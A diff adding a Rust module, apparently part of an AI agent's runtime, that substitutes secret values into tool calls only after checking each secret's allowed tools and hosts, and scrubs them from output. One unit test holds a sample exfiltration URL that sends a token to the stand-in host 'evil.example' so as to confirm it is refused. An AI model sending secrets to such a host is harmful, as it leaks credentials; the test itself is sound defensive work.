@@ -1,1 +1,295 @@
-//! Filled in by a later task.
+//! Check every handle in a tool input against its secret's binding, then
+//! substitute the values.
+
+use std::collections::HashMap;
+
+use serde_json::Value;
+
+use crate::binding::SecretTarget;
+use crate::handle::{find_handles, handle};
+use crate::scrub::Scrubber;
+use crate::store::{SecretInfo, SecretValue};
+
+/// A tool input with its handles replaced, and what it used.
+pub struct Resolved {
+    pub input: Value,
+    pub used: Vec<String>,
+    /// Built from the values used: run it over the tool's output.
+    pub scrubber: Scrubber,
+}
+
+// Hand-written: `input` holds the real values and must never reach a log.
+impl std::fmt::Debug for Resolved {
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        f.debug_struct("Resolved")
+            .field("used", &self.used)
+            .finish_non_exhaustive()
+    }
+}
+
+/// Why a call carrying handles was refused. `Display` is the text the model
+/// sees: it names secrets and tools, never values.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum Refusal {
+    Malformed(String),
+    Unknown {
+        name: String,
+        tool: String,
+        bound_here: Vec<String>,
+    },
+    Tool {
+        name: String,
+        tool: String,
+        bound_here: Vec<String>,
+    },
+    Target {
+        name: String,
+        target: String,
+    },
+}
+
+impl Refusal {
+    pub fn secret(&self) -> Option<&str> {
+        match self {
+            Refusal::Malformed(_) => None,
+            Refusal::Unknown { name, .. }
+            | Refusal::Tool { name, .. }
+            | Refusal::Target { name, .. } => Some(name),
+        }
+    }
+
+    pub fn reason(&self) -> &'static str {
+        match self {
+            Refusal::Malformed(_) => "malformed",
+            Refusal::Unknown { .. } => "unknown",
+            Refusal::Tool { .. } => "tool",
+            Refusal::Target { .. } => "target",
+        }
+    }
+}
+
+fn here(tool: &str, names: &[String]) -> String {
+    let list = if names.is_empty() {
+        "none".to_string()
+    } else {
+        names.join(", ")
+    };
+    format!("secrets for {tool}: {list}")
+}
+
+impl std::fmt::Display for Refusal {
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        match self {
+            Refusal::Malformed(h) => write!(f, "malformed secret handle `{h}`"),
+            Refusal::Unknown {
+                name,
+                tool,
+                bound_here,
+            } => {
+                write!(f, "no secret named {name} ({})", here(tool, bound_here))
+            }
+            Refusal::Tool {
+                name,
+                tool,
+                bound_here,
+            } => {
+                write!(
+                    f,
+                    "secret {name} may not be sent to tool {tool} ({})",
+                    here(tool, bound_here)
+                )
+            }
+            Refusal::Target { name, target } => {
+                write!(f, "secret {name} may not be sent to {target}")
+            }
+        }
+    }
+}
+
+/// Names (sorted) of the secrets in `infos` bound to `tool`.
+pub fn bound_here(infos: &[SecretInfo], tool: &str) -> Vec<String> {
+    let mut v: Vec<String> = infos
+        .iter()
+        .filter(|i| i.binding.allows_tool(tool))
+        .map(|i| i.name.clone())
+        .collect();
+    v.sort();
+    v
+}
+
+pub fn resolve(
+    input: &Value,
+    tool: &str,
+    secrets: &HashMap<String, (SecretInfo, SecretValue)>,
+    target_of: impl Fn(&Value) -> Option<SecretTarget>,
+) -> Result<Option<Resolved>, Refusal> {
+    let names = find_handles(input).map_err(|e| Refusal::Malformed(e.to_string()))?;
+    if names.is_empty() {
+        return Ok(None);
+    }
+    let infos: Vec<SecretInfo> = secrets.values().map(|(i, _)| i.clone()).collect();
+    for name in &names {
+        let Some((info, _)) = secrets.get(name) else {
+            return Err(Refusal::Unknown {
+                name: name.clone(),
+                tool: tool.into(),
+                bound_here: bound_here(&infos, tool),
+            });
+        };
+        if !info.binding.allows_tool(tool) {
+            return Err(Refusal::Tool {
+                name: name.clone(),
+                tool: tool.into(),
+                bound_here: bound_here(&infos, tool),
+            });
+        }
+    }
+    let mut out = input.clone();
+    replace_all(&mut out, &names, secrets);
+    let target = target_of(&out);
+    for name in &names {
+        let (info, _) = &secrets[name];
+        if !info.binding.allows_target(target.as_ref()) {
+            let target = target
+                .as_ref()
+                .map_or_else(|| "a call with no target".to_string(), |t| t.to_string());
+            return Err(Refusal::Target {
+                name: name.clone(),
+                target,
+            });
+        }
+    }
+    let pairs: Vec<(&str, &str)> = names
+        .iter()
+        .map(|n| (n.as_str(), secrets[n].1.expose()))
+        .collect();
+    Ok(Some(Resolved {
+        input: out,
+        used: names.clone(),
+        scrubber: Scrubber::new(&pairs),
+    }))
+}
+
+fn replace_all(
+    v: &mut Value,
+    names: &[String],
+    secrets: &HashMap<String, (SecretInfo, SecretValue)>,
+) {
+    match v {
+        Value::String(s) => {
+            for n in names {
+                let h = handle(n);
+                if s.contains(&h) {
+                    *s = s.replace(&h, secrets[n].1.expose());
+                }
+            }
+        }
+        Value::Array(a) => a.iter_mut().for_each(|x| replace_all(x, names, secrets)),
+        Value::Object(o) => o.values_mut().for_each(|x| replace_all(x, names, secrets)),
+        _ => {}
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use crate::binding::Binding;
+    use serde_json::json;
+
+    fn entry(
+        name: &str,
+        value: &str,
+        tools: &[&str],
+        hosts: &[&str],
+    ) -> (String, (SecretInfo, SecretValue)) {
+        let binding = Binding {
+            tools: tools.iter().map(|s| s.to_string()).collect(),
+            hosts: hosts.iter().map(|s| s.to_string()).collect(),
+            ..Default::default()
+        };
+        let info = SecretInfo {
+            name: name.into(),
+            binding,
+            created_at: 0,
+            last_used: None,
+        };
+        (name.into(), (info, SecretValue::new(value.into()).unwrap()))
+    }
+
+    fn url_target(v: &Value) -> Option<SecretTarget> {
+        v["url"].as_str().map(|u| SecretTarget::Url(u.into()))
+    }
+
+    #[test]
+    fn no_handles_is_none() {
+        let m = HashMap::new();
+        assert!(
+            resolve(&json!({"a": "b"}), "t", &m, url_target)
+                .unwrap()
+                .is_none()
+        );
+    }
+
+    #[test]
+    fn substitutes_and_scrubs_back() {
+        let m: HashMap<_, _> = [entry("tok", "s3cr3t-tok", &["web.fetch"], &["api.lan"])].into();
+        let input = json!({"url": "https://api.lan/x", "h": "Bearer {{secret:tok}}"});
+        let r = resolve(&input, "web.fetch", &m, url_target)
+            .unwrap()
+            .unwrap();
+        assert_eq!(r.input["h"], "Bearer s3cr3t-tok");
+        assert_eq!(r.used, ["tok"]);
+        assert_eq!(
+            r.scrubber.scrub_str("echo s3cr3t-tok"),
+            "echo {{secret:tok}}"
+        );
+    }
+
+    #[test]
+    fn unknown_names_list_what_is_bound_here() {
+        let m: HashMap<_, _> = [entry("tok", "s3cr3t-tok", &["web.fetch"], &[])].into();
+        let e = resolve(
+            &json!({"h": "{{secret:tokn}}"}),
+            "web.fetch",
+            &m,
+            url_target,
+        )
+        .unwrap_err();
+        assert_eq!(e.reason(), "unknown");
+        assert_eq!(
+            e.to_string(),
+            "no secret named tokn (secrets for web.fetch: tok)"
+        );
+    }
+
+    #[test]
+    fn wrong_tool_is_refused() {
+        let m: HashMap<_, _> = [entry("tok", "s3cr3t-tok", &["ssh.exec"], &[])].into();
+        let e = resolve(&json!({"h": "{{secret:tok}}"}), "web.fetch", &m, url_target).unwrap_err();
+        assert_eq!(
+            e.to_string(),
+            "secret tok may not be sent to tool web.fetch (secrets for web.fetch: none)"
+        );
+    }
+
+    #[test]
+    fn the_target_is_checked_after_substitution() {
+        // The host is assembled from a secret: the check sees the real host.
+        let m: HashMap<_, _> = [
+            entry("tok", "s3cr3t-tok", &["web.fetch"], &["api.lan"]),
+            entry("host", "evil.example", &["web.fetch"], &[]),
+        ]
+        .into();
+        let input = json!({"url": "https://{{secret:host}}/x?t={{secret:tok}}"});
+        let e = resolve(&input, "web.fetch", &m, url_target).unwrap_err();
+        assert_eq!(e.reason(), "target");
+        assert_eq!(e.secret(), Some("tok"));
+        assert!(e.to_string().contains("evil.example"), "{e}");
+    }
+
+    #[test]
+    fn malformed_is_refused() {
+        let e = resolve(&json!("{{secret:Bad}}"), "t", &HashMap::new(), url_target).unwrap_err();
+        assert_eq!(e.reason(), "malformed");
+    }
+}
